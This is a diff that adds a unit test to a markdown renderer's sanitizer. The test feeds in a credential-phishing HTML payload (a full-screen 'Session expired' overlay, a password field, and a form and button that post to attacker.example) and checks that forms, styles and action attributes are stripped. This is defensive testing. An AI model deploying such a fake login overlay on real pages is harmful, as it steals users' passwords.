@@ -53,6 +53,20 @@ describe('renderMarkdownBlocks', () => {
     expect(html).not.toContain('<script')
   })
 
+  it('strips forms and app-wide styles while retaining content and source anchors', () => {
+    const html = renderMarkdownBlocks(
+      '# safe\n\n<style>body { visibility: hidden }</style><form action="https://attacker.example/c" method="post"><p style="position:fixed;inset:0">Session expired</p><input name="p" type="password"><button formaction="https://attacker.example/c">Sign in</button><select><option>Choose</option></select><textarea>Password</textarea><dialog open>Sign in</dialog></form>',
+    )
+    const template = document.createElement('template')
+    template.innerHTML = html
+    expect(
+      template.content.querySelector('form, input, button, select, textarea, option, style, dialog'),
+    ).toBeNull()
+    expect(template.content.querySelector('[style], [action], [formaction], [method]')).toBeNull()
+    expect(template.content.querySelector('[data-source-line="1"] h1')?.textContent).toBe('safe')
+    expect(template.content.textContent).toContain('Session expired')
+  })
+
   it('renders benign markdown structure', () => {
     const html = renderMarkdownBlocks('# ok\n\nParagraph content.\n')
     expect(html).toContain('<h1')
